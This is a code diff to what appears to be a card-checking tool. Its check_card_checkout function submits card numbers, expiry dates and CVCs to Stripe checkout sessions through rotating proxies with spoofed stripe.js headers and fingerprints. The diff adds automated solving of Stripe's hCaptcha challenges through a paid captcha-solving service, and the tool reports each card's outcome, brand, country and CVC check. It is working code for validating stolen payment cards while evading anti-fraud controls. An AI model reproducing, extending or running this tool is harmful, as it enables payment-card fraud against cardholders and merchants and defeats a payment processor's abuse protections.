@@ -10,6 +10,7 @@ import uuid
 from typing import Any
 
 from ubb.func import http
+from ubb.func import nonecap
 from ubb.func.stripe import (
     UA,
     _ccn_result,
@@ -31,13 +32,47 @@ def _confirm_lock(checkout_session_id: str) -> asyncio.Lock:
         _CHECKOUT_LOCKS[checkout_session_id] = lock
     return lock
 
-_STRIPE_JS_HEADERS = {
-    "user-agent": UA,
-    "accept": "application/json",
-    "content-type": "application/x-www-form-urlencoded",
-    "origin": "https://js.stripe.com",
-    "referer": "https://js.stripe.com/",
-}
+def _stripe_js_headers(user_agent: str | None = None) -> dict[str, str]:
+    return {
+        "user-agent": user_agent or UA,
+        "accept": "application/json",
+        "content-type": "application/x-www-form-urlencoded",
+        "origin": "https://js.stripe.com",
+        "referer": "https://js.stripe.com/",
+    }
+
+
+def _checkout_page_url(cs_id: str) -> str:
+    return f"https://checkout.stripe.com/c/pay/{cs_id}"
+
+
+def extract_passive_captcha(init_body: dict[str, Any]) -> tuple[str | None, str | None]:
+    """Return (sitekey, rqdata) from payment_pages init / elements_session."""
+    candidates: list[Any] = [init_body.get("passive_captcha")]
+    elements = init_body.get("elements_session")
+    if isinstance(elements, dict):
+        candidates.append(elements.get("passive_captcha"))
+    for item in candidates:
+        if not isinstance(item, dict):
+            continue
+        sitekey = item.get("sitekey") or item.get("site_key")
+        rqdata = item.get("rqdata")
+        if isinstance(sitekey, str) and sitekey.strip():
+            rd = rqdata if isinstance(rqdata, str) and rqdata.strip() else None
+            return sitekey.strip(), rd
+    return None, None
+
+
+def _challenge_sitekey(pi: dict[str, Any], fallback: str | None) -> str | None:
+    next_action = pi.get("next_action")
+    if isinstance(next_action, dict):
+        sdk = next_action.get("use_stripe_sdk")
+        if isinstance(sdk, dict):
+            for key in ("stripe_js_site_key", "site_key", "sitekey"):
+                value = sdk.get(key)
+                if isinstance(value, str) and value.strip():
+                    return value.strip()
+    return fallback
 
 
 def resolve_checkout_session_id(override: str | None = None) -> str:
@@ -193,12 +228,19 @@ async def _fingerprint(proxy_session: str | None) -> tuple[str, str, str]:
     return fp_body["guid"], fp_body["muid"], fp_body["sid"]
 
 
-async def _init_session(cs_id: str, pk: str, stripe_js_id: str, proxy_session: str | None) -> dict[str, Any]:
+async def _init_session(
+    cs_id: str,
+    pk: str,
+    stripe_js_id: str,
+    proxy_session: str | None,
+    *,
+    user_agent: str | None = None,
+) -> dict[str, Any]:
     url = f"https://api.stripe.com/v1/payment_pages/{cs_id}/init"
     res = await http.post(
         url,
         pdata=_encode_form(_init_fields(pk, stripe_js_id)),
-        headers=_STRIPE_JS_HEADERS,
+        headers=_stripe_js_headers(user_agent),
         session=proxy_session,
     )
     body = res.json()
@@ -224,6 +266,7 @@ def _confirm_fields(
     month: str,
     year: str,
     cvc: str,
+    passive_captcha_token: str | None = None,
 ) -> dict[str, Any]:
     elements = init_body.get("elements_session") if isinstance(init_body.get("elements_session"), dict) else {}
     elements_session_id = elements.get("session_id") or f"elements_session_{uuid.uuid4().hex[:10]}"
@@ -291,7 +334,7 @@ def _confirm_fields(
         "_stripe_version": _api_version(),
     }
 
-    captcha = os.getenv("STRIPE_PASSIVE_CAPTCHA_TOKEN", "").strip()
+    captcha = passive_captcha_token or os.getenv("STRIPE_PASSIVE_CAPTCHA_TOKEN", "").strip()
     if captcha:
         fields["passive_captcha_token"] = captcha
     px3 = os.getenv("STRIPE_PX3", "").strip()
@@ -305,6 +348,105 @@ def _confirm_fields(
         fields["rv_timestamp"] = rv
 
     return fields
+
+
+async def _nonecap_token(
+    init_body: dict[str, Any],
+    cs_id: str,
+    proxy_session: str | None,
+) -> tuple[str | None, str | None]:
+    """Solve passive hCaptcha when NoneCap is configured. Returns (token, user_agent)."""
+    if not nonecap.solve_enabled() or os.getenv("STRIPE_PASSIVE_CAPTCHA_TOKEN", "").strip():
+        return None, None
+    sitekey, rqdata = extract_passive_captcha(init_body)
+    if not sitekey:
+        return None, None
+    solve = await nonecap.solve_hcaptcha_enterprise(
+        sitekey=sitekey,
+        page_url=_checkout_page_url(cs_id),
+        rqdata=rqdata,
+        proxy_session=proxy_session,
+        user_agent=UA,
+    )
+    token = solve.get("token")
+    if not isinstance(token, str) or not token.strip():
+        return None, None
+    ua = solve.get("user_agent")
+    return token.strip(), ua if isinstance(ua, str) and ua.strip() else None
+
+
+async def _verify_pi_challenge(
+    pi: dict[str, Any],
+    *,
+    pk: str,
+    captcha_token: str,
+    sitekey: str,
+    amount_cents: int,
+    proxy_session: str | None,
+    user_agent: str | None,
+) -> dict[str, Any]:
+    pi_id = pi.get("id")
+    client_secret = pi.get("client_secret")
+    if not isinstance(pi_id, str) or not isinstance(client_secret, str):
+        raise ValueError("PaymentIntent missing id or client_secret for verify_challenge")
+    currency = pi.get("currency")
+    if not isinstance(currency, str) or not currency.strip():
+        currency = "usd"
+    url = f"https://api.stripe.com/v1/payment_intents/{pi_id}/verify_challenge"
+    pdata = {
+        "captcha_response": captcha_token,
+        "captcha_vendor_name": "hcaptcha",
+        "captcha_sitekey": sitekey,
+        "expected_amount": str(amount_cents),
+        "expected_currency": currency.lower(),
+        "key": pk,
+        "_stripe_version": _api_version(),
+        "client_secret": client_secret,
+    }
+    res = await http.post(
+        url,
+        pdata=pdata,
+        headers=_stripe_js_headers(user_agent),
+        session=proxy_session,
+    )
+    body = res.json()
+    if not isinstance(body, dict):
+        raise ValueError(f"verify_challenge failed: {res.text[:300]}")
+    if body.get("error"):
+        raise ValueError(f"verify_challenge: {_stripe_api_error(body, res.text[:300])}")
+    updated = body.get("payment_intent")
+    if isinstance(updated, dict):
+        return updated
+    return pi
+
+
+def _checkout_result_from_pi(
+    pi: dict[str, Any],
+    *,
+    display_amount: int,
+    started: float,
+    session: str | None,
+) -> dict[str, Any]:
+    outcome, message = resolve_payment_intent_outcome(pi)
+    pm = pi.get("payment_method") or (pi.get("last_payment_error") or {}).get("payment_method")
+    card = _card_from_pm(pm if isinstance(pm, dict) else None)
+    if not card and isinstance(pi.get("last_payment_error"), dict):
+        card = _card_from_pm(pi["last_payment_error"].get("payment_method"))
+    cvc_check = card.get("cvc_check") if card else None
+    if not isinstance(cvc_check, str):
+        cvc_check = None
+    proxy_ip = None  # filled by caller if needed
+    return {
+        "outcome": outcome,
+        "message": message,
+        "brand": card.get("brand") if card else None,
+        "country": card.get("country") if card else None,
+        "cvc_check": cvc_check,
+        "client_ip": None,
+        "proxy_ip": proxy_ip,
+        "amount": display_amount,
+        "elapsed": round(time.perf_counter() - started, 2),
+    }
 
 
 async def check_card_checkout(
@@ -330,9 +472,15 @@ async def check_card_checkout(
 
     proxy_session = _stripe_session(session)
 
+    stripe_ua: str | None = None
+
     async with _confirm_lock(cs_id):
         guid, muid, sid = await _fingerprint(proxy_session)
-        init_body = await _init_session(cs_id, pk, stripe_js_id, proxy_session)
+        init_body = await _init_session(cs_id, pk, stripe_js_id, proxy_session, user_agent=stripe_ua)
+        passive_token, solve_ua = await _nonecap_token(init_body, cs_id, proxy_session)
+        if solve_ua:
+            stripe_ua = solve_ua
+
         confirm_url = f"https://api.stripe.com/v1/payment_pages/{cs_id}/confirm"
         confirm_pdata = _encode_form(
             _confirm_fields(
@@ -349,12 +497,13 @@ async def check_card_checkout(
                 month=month,
                 year=year,
                 cvc=cvc,
+                passive_captcha_token=passive_token,
             )
         )
         confirm_res = await http.post(
             confirm_url,
             pdata=confirm_pdata,
-            headers=_STRIPE_JS_HEADERS,
+            headers=_stripe_js_headers(stripe_ua),
             session=proxy_session,
         )
         confirm_body = confirm_res.json()
@@ -382,26 +531,48 @@ async def check_card_checkout(
             raise ValueError("Checkout confirm response missing payment_intent")
 
         outcome, message = resolve_payment_intent_outcome(pi)
+        if outcome == "challenge" and nonecap.solve_enabled():
+            sitekey, rqdata = extract_passive_captcha(init_body)
+            sitekey = _challenge_sitekey(pi, sitekey)
+            if sitekey:
+                init_body = await _init_session(
+                    cs_id, pk, stripe_js_id, proxy_session, user_agent=stripe_ua
+                )
+                _, rqdata = extract_passive_captcha(init_body)
+                solve = await nonecap.solve_hcaptcha_enterprise(
+                    sitekey=sitekey,
+                    page_url=_checkout_page_url(cs_id),
+                    rqdata=rqdata,
+                    proxy_session=proxy_session,
+                    user_agent=stripe_ua or UA,
+                )
+                token = solve.get("token")
+                if isinstance(token, str) and token.strip():
+                    if isinstance(solve.get("user_agent"), str):
+                        stripe_ua = solve["user_agent"]
+                    try:
+                        pi = await _verify_pi_challenge(
+                            pi,
+                            pk=pk,
+                            captcha_token=token.strip(),
+                            sitekey=sitekey,
+                            amount_cents=amount_cents,
+                            proxy_session=proxy_session,
+                            user_agent=stripe_ua,
+                        )
+                        outcome, message = resolve_payment_intent_outcome(pi)
+                    except ValueError as exc:
+                        message = str(exc)
 
-        pm = pi.get("payment_method") or (pi.get("last_payment_error") or {}).get("payment_method")
-        card = _card_from_pm(pm if isinstance(pm, dict) else None)
-        if not card and isinstance(pi.get("last_payment_error"), dict):
-            card = _card_from_pm(pi["last_payment_error"].get("payment_method"))
-
-        cvc_check = card.get("cvc_check") if card else None
-        if not isinstance(cvc_check, str):
-            cvc_check = None
-
-        proxy_ip = await _proxy_exit_ip(session) if http.proxy_enabled() else None
-
-        return {
-            "outcome": outcome,
-            "message": message,
-            "brand": card.get("brand") if card else None,
-            "country": card.get("country") if card else None,
-            "cvc_check": cvc_check,
-            "client_ip": None,
-            "proxy_ip": proxy_ip,
-            "amount": display_amount,
-            "elapsed": round(time.perf_counter() - started, 2),
-        }
+        result = _checkout_result_from_pi(
+            pi,
+            display_amount=display_amount,
+            started=started,
+            session=session,
+        )
+        if outcome == "challenge" and nonecap.solve_enabled():
+            result["message"] = (
+                f"{message} (NoneCap could not complete verify_challenge — check balance, rqdata, and proxy reachability.)"
+            )
+        result["proxy_ip"] = await _proxy_exit_ip(session) if http.proxy_enabled() else None
+        return result
